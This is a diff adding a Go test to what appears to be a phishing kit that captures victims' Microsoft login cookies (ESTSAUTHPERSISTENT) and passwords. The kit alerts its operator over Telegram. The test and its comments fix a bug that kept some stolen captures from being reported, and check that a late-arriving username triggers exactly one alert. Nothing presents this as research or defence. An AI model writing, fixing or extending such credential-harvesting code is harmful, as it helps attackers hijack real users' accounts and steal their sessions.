@@ -128,3 +128,36 @@ func TestAnonymousCookiesThenSignInAlerts(t *testing.T) {
 		t.Fatalf("named capture gen = %d, want 2", got)
 	}
 }
+
+// A sign-in that completes while the username is still missing (cookie-only
+// record) must not burn the alert slot: if the username arrives after the
+// quiet window has already fired, the next MarkComplete has to alert once.
+// Regression: deliver returned on the empty username and left ReportedEpoch
+// set, so the real capture never reached Telegram at all.
+func TestAnonymousCookieThenLateUsernameAlerts(t *testing.T) {
+	ds := NewDataStore("", nil)
+	ds.UpsertSession("v1", "login.microsoftonline.com", "ESTSAUTHPERSISTENT", "tok", "", "ph", time.Time{})
+	ds.MarkComplete(ds.victims["v1"])
+	// deliver runs after captureQuiet; call it directly so the test does not
+	// sit through the 3s timer.
+	ds.deliver("v1", ds.gen["v1"])
+
+	v := ds.victims["v1"]
+	if v.ReportedEpoch != 0 {
+		t.Fatalf("anonymous deliver left ReportedEpoch = %d, want 0", v.ReportedEpoch)
+	}
+	if ds.alertedKeys["v1#0"] {
+		t.Fatal("anonymous deliver left the alert key set")
+	}
+	if !v.Complete {
+		t.Fatal("completion cookie should still have marked the record complete")
+	}
+
+	// The username arrives late — the completion cookie is already there, so
+	// the capture is now real and must alert exactly once.
+	ds.UpsertCredential("v1", "late@example.com", "pw", nil, "", "", "", "ph")
+	ds.MarkComplete(v)
+	if got := ds.gen["v1"]; got != 2 {
+		t.Fatalf("late-username capture did not alert (gen = %d, want 2)", got)
+	}
+}
